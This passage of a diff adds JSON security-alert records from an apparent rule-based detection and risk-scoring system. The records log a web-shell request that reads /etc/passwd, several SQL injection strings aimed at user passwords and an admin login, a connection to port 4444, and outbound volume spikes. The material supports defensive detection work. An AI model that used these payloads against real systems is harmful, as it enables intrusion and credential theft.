+    "source_type": "oa",
+    "action": "upload",
+    "object_type": "uri",
+    "object_id": "/uploads/shell.php?c=cat+/etc/passwd",
+    "attack_type": "Path_Traversal",
+    "risk_score": 45.0,
+    "risk_level": "medium",
+    "risk_components": {
+      "rule_strength": 25,
+      "baseline_deviation": 0,
+      "behavior_sensitivity": 20,
+      "event_correlation": 0,
+      "feedback_adjustment": 0
+    },
+    "rule_hits": [
+      "URI包含路径遍历特征"
+    ],
+    "baseline_deviations": [],
+    "reason_codes": [
+      "path_traversal"
+    ],
+    "evidence": {
+      "src_ip": "45.155.205.77",
+      "uri": "/uploads/shell.php?c=cat+/etc/passwd /uploads/shell.php?c=cat+/etc/passwd /uploads/shell.php?c=cat+/etc/passwd /uploads/shell.php?c=cat+/etc/passwd",
+      "matched": "/etc/passwd"
+    },
+    "related_event_ids": [
+      "LOG-20261119-1713"
+    ],
+    "scenario_id": null,
+    "scenario_type": null,
+    "attack_chain_id": null,
+    "ai_status": "not_required",
+    "status": "new",
+    "model_version": "rule-v1",
+    "scoring_version": "risk-scoring-v1",
+    "created_at": "2026-11-29T14:44:23.226473Z",
+    "related_logs_summary": "user=unknown src_ip=45.155.205.77 action=upload result=success resource=/uploads/shell.php?c=cat+/etc/passwd"
+  },
+  {
+    "event_id": "cc6bbd77-7a7b-444a-8f5b-21d136e98beb",
+    "event_time": "2026-11-19T06:25:00Z",
+    "detect_time": "2026-11-29T14:44:23.226518Z",
+    "tenant_id": "default",
+    "user_id": null,
+    "src_ip": "10.0.0.15",
+    "host": "web-prod-01",
+    "source_type": "security_device",
+    "action": "connect",
+    "object_type": "session",
+    "object_id": "45.77.128.203:4444",
+    "attack_type": "Suspicious_Outbound",
+    "risk_score": 35.0,
+    "risk_level": "medium",
+    "risk_components": {
+      "rule_strength": 25,
+      "baseline_deviation": 0,
+      "behavior_sensitivity": 0,
+      "event_correlation": 10,
+      "feedback_adjustment": 0
+    },
+    "rule_hits": [
+      "内网资产向外部非常用端口发起连接"
+    ],
+    "baseline_deviations": [],
+    "reason_codes": [
+      "suspicious_outbound"
+    ],
+    "evidence": {
+      "internal_ip": "10.0.0.15",
+      "external_ip": "45.77.128.203",
+      "external_port": 4444,
+      "conn_state": "conn_state=SF;duration=61.2"
+    },
+    "related_event_ids": [
+      "LOG-20261119-1715"
+    ],
+    "scenario_id": null,
+    "scenario_type": null,
+    "attack_chain_id": null,
+    "ai_status": "not_required",
+    "status": "new",
+    "model_version": "rule-v1",
+    "scoring_version": "risk-scoring-v1",
+    "created_at": "2026-11-29T14:44:23.226518Z",
+    "related_logs_summary": "user=unknown src_ip=10.0.0.15 action=connect result=success resource=45.77.128.203:4444"
+  },
+  {
+    "event_id": "anom-c9d38ff4676b544b383d9f55951dd0be",
+    "event_time": "2026-11-19T18:05:30Z",
+    "detect_time": "2026-11-29T14:44:23.218840Z",
+    "tenant_id": "default",
+    "user_id": "ops_zhang",
+    "src_ip": "10.0.0.66",
+    "host": "web-prod-01",
+    "source_type": "oa",
+    "action": "admin_access",
+    "object_type": "uri",
+    "object_id": "/admin/deploy.php",
+    "attack_type": "privilege_abuse",
+    "risk_score": 45.0,
+    "risk_level": "medium",
+    "risk_components": {
+      "rule_strength": 25,
+      "baseline_deviation": 10,
+      "behavior_sensitivity": 20,
+      "event_correlation": 0,
+      "feedback_adjustment": -10
+    },
+    "rule_hits": [
+      "普通用户访问admin接口"
+    ],
+    "baseline_deviations": [],
+    "reason_codes": [
+      "admin_resource_access",
+      "maintenance_window",
+      "allowlisted_context"
+    ],
+    "evidence": {
+      "resource": "/admin/deploy.php",
+      "user_id": "ops_zhang",
+      "risk_mitigations": [
+        "maintenance_window",
+        "allowlisted_context"
+      ]
+    },
+    "related_event_ids": [
+      "LOG-20261119-1602"
+    ],
+    "scenario_id": null,
+    "scenario_type": null,
+    "attack_chain_id": null,
+    "ai_status": "not_required",
+    "status": "new",
+    "model_version": "rule-v1",
+    "scoring_version": "risk-scoring-v1",
+    "created_at": "2026-11-29T14:44:23.218840Z",
+    "related_logs_summary": "user=ops_zhang src_ip=10.0.0.66 action=admin_access result=success resource=/admin/deploy.php"
+  },
+  {
+    "event_id": "a3cead76-9a6f-4849-a9a1-c30ec7480069",
+    "event_time": "2026-11-19T18:12:00Z",
+    "detect_time": "2026-11-29T14:44:23.226594Z",
+    "tenant_id": "default",
+    "user_id": null,
+    "src_ip": "198.51.100.201",
+    "host": "web-prod-01",
+    "source_type": "oa",
+    "action": "api_call",
+    "object_type": "uri",
+    "object_id": "/api/user?id=1%27%20AND%20SLEEP%285%29--",
+    "attack_type": "SQL_Injection",
+    "risk_score": 45.0,
+    "risk_level": "medium",
+    "risk_components": {
+      "rule_strength": 25,
+      "baseline_deviation": 0,
+      "behavior_sensitivity": 20,
+      "event_correlation": 0,
+      "feedback_adjustment": 0
+    },
+    "rule_hits": [
+      "URI/载荷包含SQL注入特征"
+    ],
+    "baseline_deviations": [],
+    "reason_codes": [
+      "sql_injection"
+    ],
+    "evidence": {
+      "src_ip": "198.51.100.201",
+      "uri": "/api/user?id=1' AND SLEEP(5)-- /api/user?id=1' AND SLEEP(5)-- /api/user?id=1%27%20AND%20SLEEP%285%29-- /api/user?id=1%27%20AND%20SLEEP%285%29--",
+      "payload": "",
+      "matched": "SLEEP(",
+      "status_code": 200
+    },
+    "related_event_ids": [
+      "LOG-20261119-1605"
+    ],
+    "scenario_id": null,
+    "scenario_type": null,
+    "attack_chain_id": null,
+    "ai_status": "not_required",
+    "status": "new",
+    "model_version": "rule-v1",
+    "scoring_version": "risk-scoring-v1",
+    "created_at": "2026-11-29T14:44:23.226594Z",
+    "related_logs_summary": "user=unknown src_ip=198.51.100.201 action=api_call result=success resource=/api/user?id=1%27%20AND%20SLEEP%285%29--"
+  },
+  {
+    "event_id": "7ca1a7d4-cd3a-4caf-b8e9-bc5071866f4c",
+    "event_time": "2026-11-19T18:14:00Z",
+    "detect_time": "2026-11-29T14:44:23.226631Z",
+    "tenant_id": "default",
+    "user_id": null,
+    "src_ip": "198.51.100.201",
+    "host": "web-prod-01",
+    "source_type": "oa",
+    "action": "api_call",
+    "object_type": "uri",
+    "object_id": "/api/user?id=1%20UNION%20SELECT%20username,password%20FROM%20users--",
+    "attack_type": "SQL_Injection",
+    "risk_score": 45.0,
+    "risk_level": "medium",
+    "risk_components": {
+      "rule_strength": 25,
+      "baseline_deviation": 0,
+      "behavior_sensitivity": 20,
+      "event_correlation": 0,
+      "feedback_adjustment": 0
+    },
+    "rule_hits": [
+      "URI/载荷包含SQL注入特征"
+    ],
+    "baseline_deviations": [],
+    "reason_codes": [
+      "sql_injection"
+    ],
+    "evidence": {
+      "src_ip": "198.51.100.201",
+      "uri": "/api/user?id=1 UNION SELECT username,password FROM users-- /api/user?id=1 UNION SELECT username,password FROM users-- /api/user?id=1%20UNION%20SELECT%20username,password%20FROM%20users-- /api/user?id=1%20UNION%20SELECT%20username,password%20FROM%20users--",
+      "payload": "",
+      "matched": "UNION SELECT",
+      "status_code": 200
+    },
+    "related_event_ids": [
+      "LOG-20261119-1606"
+    ],
+    "scenario_id": null,
+    "scenario_type": null,
+    "attack_chain_id": null,
+    "ai_status": "not_required",
+    "status": "new",
+    "model_version": "rule-v1",
+    "scoring_version": "risk-scoring-v1",
+    "created_at": "2026-11-29T14:44:23.226631Z",
+    "related_logs_summary": "user=unknown src_ip=198.51.100.201 action=api_call result=success resource=/api/user?id=1%20UNION%20SELECT%20username,password%20FROM%20users--"
+  },
+  {
+    "event_id": "cdf68ae8-d6b2-48bf-b5b5-9cc61c55ca86",
+    "event_time": "2026-11-19T18:15:00Z",
+    "detect_time": "2026-11-29T14:44:23.226677Z",
+    "tenant_id": "default",
+    "user_id": null,
+    "src_ip": "198.51.100.201",
+    "host": "web-prod-01",
+    "source_type": "security_device",
+    "action": "api_call",
+    "object_type": "uri",
+    "object_id": "/api/user?id=1%20UNION%20SELECT%20username,password%20FROM%20users--",
+    "attack_type": "SQL_Injection",
+    "risk_score": 45.0,
+    "risk_level": "medium",
+    "risk_components": {
+      "rule_strength": 25,
+      "baseline_deviation": 0,
+      "behavior_sensitivity": 20,
+      "event_correlation": 0,
+      "feedback_adjustment": 0
+    },
+    "rule_hits": [
+      "URI/载荷包含SQL注入特征"
+    ],
+    "baseline_deviations": [],
+    "reason_codes": [
+      "sql_injection"
+    ],
+    "evidence": {
+      "src_ip": "198.51.100.201",
+      "uri": "/api/user?id=1 UNION SELECT username,password FROM users-- /api/user?id=1 UNION SELECT username,password FROM users-- /api/user?id=1%20UNION%20SELECT%20username,password%20FROM%20users-- /api/user?id=1%20UNION%20SELECT%20username,password%20FROM%20users--",
+      "payload": "host=shop.anheng-lab.cn",
+      "matched": "UNION SELECT",
+      "status_code": 200
+    },
+    "related_event_ids": [
+      "LOG-20261119-1607"
+    ],
+    "scenario_id": null,
+    "scenario_type": null,
+    "attack_chain_id": null,
+    "ai_status": "not_required",
+    "status": "new",
+    "model_version": "rule-v1",
+    "scoring_version": "risk-scoring-v1",
+    "created_at": "2026-11-29T14:44:23.226677Z",
+    "related_logs_summary": "user=unknown src_ip=198.51.100.201 action=api_call result=success resource=/api/user?id=1%20UNION%20SELECT%20username,password%20FROM%20users--"
+  },
+  {
+    "event_id": "b3b4e6af-7e46-40d2-80ec-273e00981d76",
+    "event_time": "2026-11-19T18:25:00Z",
+    "detect_time": "2026-11-29T14:44:23.226750Z",
+    "tenant_id": "default",
+    "user_id": null,
+    "src_ip": "198.51.100.201",
+    "host": "web-prod-01",
+    "source_type": "oa",
+    "action": "api_call",
+    "object_type": "uri",
+    "object_id": "/api/user?id=1%27%20OR%20%271%27%3D%271",
+    "attack_type": "SQL_Injection",
+    "risk_score": 45.0,
+    "risk_level": "medium",
+    "risk_components": {
+      "rule_strength": 25,
+      "baseline_deviation": 0,
+      "behavior_sensitivity": 20,
+      "event_correlation": 0,
+      "feedback_adjustment": 0
+    },
+    "rule_hits": [
+      "URI/载荷包含SQL注入特征"
+    ],
+    "baseline_deviations": [],
+    "reason_codes": [
+      "sql_injection"
+    ],
+    "evidence": {
+      "src_ip": "198.51.100.201",
+      "uri": "/api/user?id=1' OR '1'='1 /api/user?id=1' OR '1'='1 /api/user?id=1%27%20OR%20%271%27%3D%271 /api/user?id=1%27%20OR%20%271%27%3D%271",
+      "payload": "",
+      "matched": "' OR '",
+      "status_code": 200
+    },
+    "related_event_ids": [
+      "LOG-20261119-1611"
+    ],
+    "scenario_id": null,
+    "scenario_type": null,
+    "attack_chain_id": null,
+    "ai_status": "not_required",
+    "status": "new",
+    "model_version": "rule-v1",
+    "scoring_version": "risk-scoring-v1",
+    "created_at": "2026-11-29T14:44:23.226750Z",
+    "related_logs_summary": "user=unknown src_ip=198.51.100.201 action=api_call result=success resource=/api/user?id=1%27%20OR%20%271%27%3D%271"
+  },
+  {
+    "event_id": "c874758f-b462-4758-91d6-ed61de26621e",
+    "event_time": "2026-11-19T18:40:00Z",
+    "detect_time": "2026-11-29T14:44:23.226812Z",
+    "tenant_id": "default",
+    "user_id": null,
+    "src_ip": "198.51.100.201",
+    "host": "web-prod-01",
+    "source_type": "oa",
+    "action": "login",
+    "object_type": "uri",
+    "object_id": "/admin/login.php",
+    "attack_type": "SQL_Injection",
+    "risk_score": 45.0,
+    "risk_level": "medium",
+    "risk_components": {
+      "rule_strength": 25,
+      "baseline_deviation": 0,
+      "behavior_sensitivity": 20,
+      "event_correlation": 0,
+      "feedback_adjustment": 0
+    },
+    "rule_hits": [
+      "URI/载荷包含SQL注入特征"
+    ],
+    "baseline_deviations": [],
+    "reason_codes": [
+      "sql_injection"
+    ],
+    "evidence": {
+      "src_ip": "198.51.100.201",
+      "uri": "/admin/login.php /admin/login.php /admin/login.php /admin/login.php",
+      "payload": "username=admin&password=***' OR 1=1-- ",
+      "matched": "OR 1=1",
+      "status_code": 200
+    },
+    "related_event_ids": [
+      "LOG-20261119-1614"
+    ],
+    "scenario_id": null,
+    "scenario_type": null,
+    "attack_chain_id": null,
+    "ai_status": "not_required",
+    "status": "new",
+    "model_version": "rule-v1",
+    "scoring_version": "risk-scoring-v1",
+    "created_at": "2026-11-29T14:44:23.226812Z",
+    "related_logs_summary": "user=unknown src_ip=198.51.100.201 action=login result=success resource=/admin/login.php"
+  },
+  {
+    "event_id": "anom-18c92788f09363e2196bfb5bdd4d919c",
+    "event_time": "2026-11-19T18:40:00Z",
+    "detect_time": "2026-11-29T14:44:23.219053Z",
+    "tenant_id": "default",
+    "user_id": null,
+    "src_ip": "198.51.100.201",
+    "host": "web-prod-01",
+    "source_type": "oa",
+    "action": "login",
+    "object_type": "uri",
+    "object_id": "/admin/login.php",
+    "attack_type": "suspicious_login",
+    "risk_score": 22.0,
+    "risk_level": "low",
+    "risk_components": {
+      "rule_strength": 15,
+      "baseline_deviation": 15,
+      "behavior_sensitivity": 0,
+      "event_correlation": 0,
+      "feedback_adjustment": -8
+    },
+    "rule_hits": [
+      "非工作时间登录"
+    ],
+    "baseline_deviations": [
+      {
+        "feature": "baseline_history",
+        "profile_group": "why",
+        "expected": "sufficient_user_baseline",
+        "actual": "user unknown has no baseline",
+        "deviation_type": "insufficient_history",
+        "severity": "medium",
+        "confidence": 0.0,
+        "evidence_source": "global",
+        "sample_days": 0
+      }
+    ],
+    "reason_codes": [
+      "rare_login_hour",
+      "maintenance_window"
+    ],
+    "evidence": {
+      "event_hour": 18,
+      "work_hours": "9:00-18:00",
+      "risk_mitigations": [
+        "maintenance_window"
+      ]
+    },
+    "related_event_ids": [
+      "LOG-20261119-1614"
+    ],
+    "scenario_id": null,
+    "scenario_type": null,
+    "attack_chain_id": null,
+    "ai_status": "not_required",
+    "status": "new",
+    "model_version": "rule-v1",
+    "scoring_version": "risk-scoring-v1",
+    "created_at": "2026-11-29T14:44:23.219053Z",
+    "related_logs_summary": "user=unknown src_ip=198.51.100.201 action=login result=success resource=/admin/login.php"
+  },
+  {
+    "event_id": "anom-7e15f8612f54c9dc5c6d8aa5062161b1",
+    "event_time": "2026-11-19T19:00:00Z",
+    "detect_time": "2026-11-29T14:44:23.219475Z",
+    "tenant_id": "default",
+    "user_id": "ops",
+    "src_ip": "10.0.0.66",
+    "host": "web-prod-01",
+    "source_type": "vpn",
+    "action": "login",
+    "object_type": "session",
+    "object_id": "sshd",
+    "attack_type": "suspicious_login",
+    "risk_score": 20.0,
+    "risk_level": "low",
+    "risk_components": {
+      "rule_strength": 15,
+      "baseline_deviation": 15,
+      "behavior_sensitivity": 0,
+      "event_correlation": 0,
+      "feedback_adjustment": -10
+    },
+    "rule_hits": [
+      "非工作时间登录"
+    ],
+    "baseline_deviations": [
+      {
+        "feature": "event_hour",
+        "profile_group": "time",
+        "expected": [
+          "02:00-17:00"
+        ],
+        "actual": "19:00",
+        "deviation_type": "outside_active_hours",
+        "severity": "medium",
+        "confidence": 0.92,
+        "evidence_source": "user_baseline",
+        "sample_days": 7,
+        "period_type": "global",
+        "period_key": "all",
+        "model_version": "baseline-v1",
+        "fallback_level": "none"
+      }
+    ],
+    "reason_codes": [
+      "rare_login_hour",
+      "maintenance_window",
+      "allowlisted_context"
+    ],
+    "evidence": {
+      "event_hour": 19,
+      "work_hours": "9:00-18:00",
+      "risk_mitigations": [
+        "maintenance_window",
+        "allowlisted_context"
+      ]
+    },
+    "related_event_ids": [
+      "LOG-20261119-1618"
+    ],
+    "scenario_id": null,
+    "scenario_type": null,
+    "attack_chain_id": null,
+    "ai_status": "not_required",
+    "status": "new",
+    "model_version": "rule-v1",
+    "scoring_version": "risk-scoring-v1",
+    "created_at": "2026-11-29T14:44:23.219475Z",
+    "related_logs_summary": "user=ops src_ip=10.0.0.66 action=login result=success resource=sshd"
+  },
+  {
+    "event_id": "anom-63d2821420eb942a330f2c21bcb55a15",
+    "event_time": "2026-11-20T07:37:00Z",
+    "detect_time": "2026-11-29T14:44:23.219803Z",
+    "tenant_id": "default",
+    "user_id": "ops_li",
+    "src_ip": "10.0.0.45",
+    "host": "web-prod-01",
+    "source_type": "oa",
+    "action": "admin_access",
+    "object_type": "uri",
+    "object_id": "/admin/dashboard.php",
+    "attack_type": "privilege_abuse",
+    "risk_score": 45.0,
+    "risk_level": "medium",
+    "risk_components": {
+      "rule_strength": 25,
+      "baseline_deviation": 10,
+      "behavior_sensitivity": 20,
+      "event_correlation": 0,
+      "feedback_adjustment": -10
+    },
+    "rule_hits": [
+      "普通用户访问admin接口"
+    ],
+    "baseline_deviations": [],
+    "reason_codes": [
+      "admin_resource_access",
+      "allowlisted_context"
+    ],
+    "evidence": {
+      "resource": "/admin/dashboard.php",
+      "user_id": "ops_li",
+      "risk_mitigations": [
+        "allowlisted_context"
+      ]
+    },
+    "related_event_ids": [
+      "LOG-20261120-1909"
+    ],
+    "scenario_id": null,
+    "scenario_type": null,
+    "attack_chain_id": null,
+    "ai_status": "not_required",
+    "status": "new",
+    "model_version": "rule-v1",
+    "scoring_version": "risk-scoring-v1",
+    "created_at": "2026-11-29T14:44:23.219803Z",
+    "related_logs_summary": "user=ops_li src_ip=10.0.0.45 action=admin_access result=success resource=/admin/dashboard.php"
+  },
+  {
+    "event_id": "anom-153f2cc643f25e52e8a461924cd6c87a",
+    "event_time": "2026-11-20T07:42:00Z",
+    "detect_time": "2026-11-29T14:44:23.219882Z",
+    "tenant_id": "default",
+    "user_id": "ops_li",
+    "src_ip": "10.0.0.45",
+    "host": "web-prod-01",
+    "source_type": "oa",
+    "action": "admin_access",
+    "object_type": "uri",
+    "object_id": "/admin/order_list.php?page=1",
+    "attack_type": "privilege_abuse",
+    "risk_score": 50.0,
+    "risk_level": "medium",
+    "risk_components": {
+      "rule_strength": 25,
+      "baseline_deviation": 25,
+      "behavior_sensitivity": 20,
+      "event_correlation": 0,
+      "feedback_adjustment": -10
+    },
+    "rule_hits": [
+      "普通用户访问admin接口"
+    ],
+    "baseline_deviations": [
+      {
+        "feature": "resource",
+        "profile_group": "access",
+        "expected": [
+          "/admin/dashboard.php",
+          "/api/order/cancel",
+          "/admin/logout.php",
+          "sshd",
+          "/comment.php?post=88"
+        ],
+        "actual": "/admin/order_list.php?page=1",
+        "deviation_type": "sensitive_resource_access",
+        "severity": "high",
+        "confidence": 0.8,
+        "evidence_source": "user_baseline",
+        "sample_days": 2,
+        "period_type": "global",
+        "period_key": "all",
+        "model_version": "baseline-v1",
+        "fallback_level": "none"
+      }
+    ],
+    "reason_codes": [
+      "admin_resource_access",
+      "allowlisted_context"
+    ],
+    "evidence": {
+      "resource": "/admin/order_list.php?page=1",
+      "user_id": "ops_li",
+      "risk_mitigations": [
+        "allowlisted_context"
+      ],
+      "downgraded_by": "maintenance_window_or_allowlist"
+    },
+    "related_event_ids": [
+      "LOG-20261120-1911"
+    ],
+    "scenario_id": null,
+    "scenario_type": null,
+    "attack_chain_id": null,
+    "ai_status": "pending",
+    "status": "new",
+    "model_version": "rule-v1",
+    "scoring_version": "risk-scoring-v1",
+    "created_at": "2026-11-29T14:44:23.219882Z",
+    "related_logs_summary": "user=ops_li src_ip=10.0.0.45 action=admin_access result=success resource=/admin/order_list.php?page=1"
+  },
+  {
+    "event_id": "anom-6c3b6ba2c49c0821d1b2b18c12ff1cd2",
+    "event_time": "2026-11-20T07:50:00Z",
+    "detect_time": "2026-11-29T14:44:23.219999Z",
+    "tenant_id": "default",
+    "user_id": "ops_li",
+    "src_ip": "10.0.0.45",
+    "host": "web-prod-01",
+    "source_type": "oa",
+    "action": "logout",
+    "object_type": "uri",
+    "object_id": "/admin/logout.php",
+    "attack_type": "privilege_abuse",
+    "risk_score": 45.0,
+    "risk_level": "medium",
+    "risk_components": {
+      "rule_strength": 25,
+      "baseline_deviation": 10,
+      "behavior_sensitivity": 20,
+      "event_correlation": 0,
+      "feedback_adjustment": -10
+    },
+    "rule_hits": [
+      "普通用户访问admin接口"
+    ],
+    "baseline_deviations": [],
+    "reason_codes": [
+      "admin_resource_access",
+      "allowlisted_context"
+    ],
+    "evidence": {
+      "resource": "/admin/logout.php",
+      "user_id": "ops_li",
+      "risk_mitigations": [
+        "allowlisted_context"
+      ]
+    },
+    "related_event_ids": [
+      "LOG-20261120-1914"
+    ],
+    "scenario_id": null,
+    "scenario_type": null,
+    "attack_chain_id": null,
+    "ai_status": "not_required",
+    "status": "new",
+    "model_version": "rule-v1",
+    "scoring_version": "risk-scoring-v1",
+    "created_at": "2026-11-29T14:44:23.219999Z",
+    "related_logs_summary": "user=ops_li src_ip=10.0.0.45 action=logout result=success resource=/admin/logout.php"
+  },
+  {
+    "event_id": "5d679689-a78a-4ce2-aed3-368ed0a8f437",
+    "event_time": "2026-11-20T08:00:00Z",
+    "detect_time": "2026-11-29T14:44:23.227085Z",
+    "tenant_id": "default",
+    "user_id": null,
+    "src_ip": "10.0.0.15",
+    "host": "web-prod-01",
+    "source_type": "security_device",
+    "action": "connect",
+    "object_type": "session",
+    "object_id": "20.205.243.166:443",
+    "attack_type": "Data_Exfiltration",
+    "risk_score": 45.0,
+    "risk_level": "medium",
+    "risk_components": {
+      "rule_strength": 25,
+      "baseline_deviation": 0,
+      "behavior_sensitivity": 20,
+      "event_correlation": 0,
+      "feedback_adjustment": 0
+    },
+    "rule_hits": [
+      "内网资产向外部地址单次传输大流量"
+    ],
+    "baseline_deviations": [],
+    "reason_codes": [
+      "outbound_volume_spike"
+    ],
+    "evidence": {
+      "internal_ip": "10.0.0.15",
+      "external_ip": "20.205.243.166",
+      "bytes_out": 118000
+    },
+    "related_event_ids": [
+      "LOG-20261120-1916"
+    ],
+    "scenario_id": null,
+    "scenario_type": null,
+    "attack_chain_id": null,
+    "ai_status": "not_required",
+    "status": "new",
+    "model_version": "rule-v1",
+    "scoring_version": "risk-scoring-v1",
+    "created_at": "2026-11-29T14:44:23.227085Z",
+    "related_logs_summary": "user=unknown src_ip=10.0.0.15 action=connect result=success resource=20.205.243.166:443"
+  },
+  {
+    "event_id": "anom-f754bb5721ea85ee7cd8f3817f35eb4f",
+    "event_time": "2026-11-20T15:05:00Z",
+    "detect_time": "2026-11-29T14:44:23.220098Z",
+    "tenant_id": "default",
+    "user_id": "backup",
+    "src_ip": "10.0.0.40",
+    "host": "db-core-01",
+    "source_type": "vpn",
+    "action": "login",
+    "object_type": "session",
+    "object_id": "sshd",
+    "attack_type": "account_takeover",
+    "risk_score": 25.0,
+    "risk_level": "low",
+    "risk_components": {
+      "rule_strength": 20,
+      "baseline_deviation": 15,
+      "behavior_sensitivity": 0,
+      "event_correlation": 0,
+      "feedback_adjustment": -10
+    },
+    "rule_hits": [
+      "新IP登录"
+    ],
+    "baseline_deviations": [],
+    "reason_codes": [
+      "new_source_ip",
+      "allowlisted_context"
+    ],
+    "evidence": {
+      "user_id": "backup",
+      "new_ip": "10.0.0.40",
+      "risk_mitigations": [
+        "allowlisted_context"
+      ]
+    },
+    "related_event_ids": [
+      "LOG-20261120-1801"
+    ],
+    "scenario_id": null,
+    "scenario_type": null,
+    "attack_chain_id": null,
+    "ai_status": "not_required",
+    "status": "new",
+    "model_version": "rule-v1",
+    "scoring_version": "risk-scoring-v1",
+    "created_at": "2026-11-29T14:44:23.220098Z",
+    "related_logs_summary": "user=backup src_ip=10.0.0.40 action=login result=success resource=sshd"
+  },
+  {
+    "event_id": "41225918-e2aa-4a1c-87e3-415f145629a8",
+    "event_time": "2026-11-20T16:20:00Z",
+    "detect_time": "2026-11-29T14:44:23.227256Z",
+    "tenant_id": "default",
+    "user_id": null,
+    "src_ip": "10.0.0.15",
+    "host": "web-prod-01",
+    "source_type": "security_device",
+    "action": "connect",
+    "object_type": "session",
+    "object_id": "20.205.243.166:443",
+    "attack_type": "Data_Exfiltration",
+    "risk_score": 45.0,
+    "risk_level": "medium",
+    "risk_components": {
+      "rule_strength": 25,
+      "baseline_deviation": 0,
+      "behavior_sensitivity": 20,
+      "event_correlation": 0,
+      "feedback_adjustment": 0
+    },
+    "rule_hits": [
+      "内网资产向外部地址单次传输大流量"
+    ],
+    "baseline_deviations": [],
+    "reason_codes": [
+      "outbound_volume_spike"
+    ],
+    "evidence": {
+      "internal_ip": "10.0.0.15",
+      "external_ip": "20.205.243.166",
+      "bytes_out": 119000
+    },
+    "related_event_ids": [
+      "LOG-20261120-1813"
+    ],
+    "scenario_id": null,
+    "scenario_type": null,
+    "attack_chain_id": null,
+    "ai_status": "not_required",
+    "status": "new",
+    "model_version": "rule-v1",
+    "scoring_version": "risk-scoring-v1",
+    "created_at": "2026-11-29T14:44:23.227256Z",
+    "related_logs_summary": "user=unknown src_ip=10.0.0.15 action=connect result=success resource=20.205.243.166:443"
+  },
+  {
+    "event_id": "804655ce-bf9f-4bf2-a75f-a0e014a19ef0",
+    "event_time": "2026-11-21T04:01:20Z",
+    "detect_time": "2026-11-29T14:44:23.227459Z",
+    "tenant_id": "default",
+    "user_id": null,
+    "src_ip": "203.0.113.222",
+    "host": "web-prod-01",
+    "source_type": "oa",
+    "action": "api_call",
+    "object_type": "uri",
+    "object_id": "/api/user?id=1%20UNION%20SELECT%20password%20FROM%20users",
+    "attack_type": "SQL_Injection",
+    "risk_score": 45.0,
+    "risk_level": "medium",
+    "risk_components": {
+      "rule_strength": 25,
+      "baseline_deviation": 0,
+      "behavior_sensitivity": 20,
+      "event_correlation": 0,
+      "feedback_adjustment": 0
+    },
+    "rule_hits": [
+      "URI/载荷包含SQL注入特征"
+    ],
+    "baseline_deviations": [],
+    "reason_codes": [
+      "sql_injection"
+    ],
+    "evidence": {
+      "src_ip": "203.0.113.222",
+      "uri": "/api/user?id=1 UNION SELECT password FROM users /api/user?id=1 UNION SELECT password FROM users /api/user?id=1%20UNION%20SELECT%20password%20FROM%20users /api/user?id=1%20UNION%20SELECT%20password%20FROM%20users",
+      "payload": "",
+      "matched": "UNION SELECT",
+      "status_code": 500
+    },
+    "related_event_ids": [
+      "LOG-20261121-2003"
+    ],
+    "scenario_id": null,
+    "scenario_type": null,
+    "attack_chain_id": null,
+    "ai_status": "not_required",
+    "status": "new",
+    "model_version": "rule-v1",
+    "scoring_version": "risk-scoring-v1",
+    "created_at": "2026-11-29T14:44:23.227459Z",
+    "related_logs_summary": "user=unknown src_ip=203.0.113.222 action=api_call result=error resource=/api/user?id=1%20UNION%20SELECT%20password%20FROM%20users"
+  },
+  {
+    "event_id": "8e255274-4b16-4919-b31a-bd31ed55c22c",
+    "event_time": "2026-11-21T04:02:00Z",
+    "detect_time": "2026-11-29T14:44:23.227560Z",
+    "tenant_id": "default",
+    "user_id": null,
+    "src_ip": "203.0.113.222",
+    "host": "web-prod-01",
+    "source_type": "oa",
+    "action": "upload",
+    "object_type": "uri",
+    "object_id": "/upload.php",
+    "attack_type": "Malicious_Upload",
+    "risk_score": 45.0,
+    "risk_level": "medium",
+    "risk_components": {
+      "rule_strength": 25,
+      "baseline_deviation": 0,
+      "behavior_sensitivity": 20,
+      "event_correlation": 0,
+      "feedback_adjustment": 0
+    },
+    "rule_hits": [
+      "检测到可执行脚本上传特征"
+    ],
+    "baseline_deviations": [],
+    "reason_codes": [
+      "malicious_upload"
+    ],
+    "evidence": {
+      "src_ip": "203.0.113.222",
+      "uri": "/upload.php /upload.php /upload.php /upload.php",
+      "payload": "",
+      "status_code": 403
+    },
+    "related_event_ids": [
+      "LOG-20261121-2004"
+    ],
+    "scenario_id": null,
+    "scenario_type": null,
+    "attack_chain_id": null,
+    "ai_status": "not_required",
+    "status": "new",
+    "model_version": "rule-v1",
+    "scoring_version": "risk-scoring-v1",
+    "created_at": "2026-11-29T14:44:23.227560Z",
+    "related_logs_summary": "user=unknown src_ip=203.0.113.222 action=upload result=fail resource=/upload.php"
   }
 ]
